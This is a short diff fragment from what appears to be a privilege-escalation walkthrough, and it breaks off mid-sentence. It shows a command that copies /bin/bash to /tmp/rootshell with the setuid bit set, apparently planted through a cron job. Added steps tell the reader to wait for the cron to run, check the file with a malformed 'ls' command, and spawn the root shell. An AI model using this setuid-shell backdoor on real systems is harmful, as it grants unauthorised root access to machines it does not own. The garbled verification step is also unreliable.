@@ -45,5 +45,9 @@ cp /bin/bash /tmp/rootshell && chmod u+s /tmp/rootshell
 EOF
 ```
 
+2. Wait for the cron to fire, then verify with this: 
 
 
+` ls `la /tmp/rootshell`
+
+Spawn the root shell and then continue to 
